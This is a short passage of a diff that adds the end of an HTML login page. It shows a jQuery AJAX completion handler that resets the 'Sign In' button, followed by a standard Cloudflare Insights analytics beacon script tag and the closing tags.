+            },
+            complete: function(){
+                loginBusy = false;
+                $btn.prop('disabled', false);
+                $btn.html('Sign In');
+            }
+        });
+    });
+});
+</script>
+
+<script defer src="https://static.cloudflareinsights.com/beacon.min.js/v833ccba57c9e4d2798f2e76cebdd09a11778172276447" integrity="sha512-57MDmcccJXYtNnH+ZiBwzC4jb2rvgVCEokYN+L/nLlmO8rfYT/gIpW2A569iJ/3b+0UEasghjuZH/ma3wIs/EQ==" data-cf-beacon='{"version":"2024.11.0","token":"6328b21693df44b5b02f344e2a0dd911","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
+</body>
+</html>
